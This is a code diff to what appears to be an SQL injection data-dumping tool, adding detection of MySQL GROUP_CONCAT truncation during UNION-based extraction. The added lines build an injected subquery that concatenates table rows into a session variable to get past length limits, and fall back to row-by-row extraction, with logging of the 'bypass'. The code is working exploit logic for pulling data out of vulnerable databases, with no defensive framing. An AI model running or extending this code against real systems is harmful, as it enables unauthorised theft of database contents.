@@ -923,6 +923,43 @@ class MultiUnionDumper:
 
         raw = await self._extract_single(profile, session, sub_query)
         if raw:
+            # v5.0: GROUP_CONCAT truncation detection
+            # MySQL default group_concat_max_len = 1024. If result length is
+            # exactly 1024 or data ends abruptly (no proper row separator),
+            # the aggregation was truncated — fall back to row-by-row.
+            raw_len = len(raw)
+            truncation_thresholds = {1024, 4096, 8192, 16384, 65536}  # common limits
+            likely_truncated = (
+                raw_len in truncation_thresholds
+                or (raw_len > 0 and not raw.endswith('>') and '<br>' in raw
+                    and '||' in raw.split('<br>')[-1]
+                    and len(raw.split('<br>')[-1].split('||')) < len(columns))
+            )
+            if likely_truncated and dbms == "mysql":
+                # Try to increase group_concat_max_len via stacked query or session variable
+                logger.warning(
+                    f"[UnionDump] GROUP_CONCAT likely truncated at {raw_len} bytes "
+                    f"for {table} — switching to row-by-row fallback"
+                )
+                # Attempt SET SESSION injection (works on stacked-query capable targets)
+                try:
+                    set_expr = "(SELECT(@:=0)x FROM(SELECT(@:=CONCAT(@,0x3c62723e," + row_expr + \
+                               "))FROM " + table + " LIMIT " + str(offset) + "," + str(count) + ")x)"
+                    alt_raw = await self._extract_single(profile, session, set_expr)
+                    if alt_raw and len(alt_raw) > raw_len:
+                        raw = alt_raw
+                        likely_truncated = False
+                        logger.info(f"[UnionDump] Variable-concat bypass recovered {len(alt_raw)} bytes")
+                except Exception:
+                    pass
+
+                if likely_truncated:
+                    # Fall back to row-by-row extraction
+                    logger.info(f"[UnionDump] Falling back to row-by-row for {table}")
+                    return await self._extract_rows_raw(
+                        profile, session, columns, table, "1=1", offset, count
+                    )
+
             for raw_row in raw.split("<br>"):
                 raw_row = raw_row.strip()
                 if not raw_row:
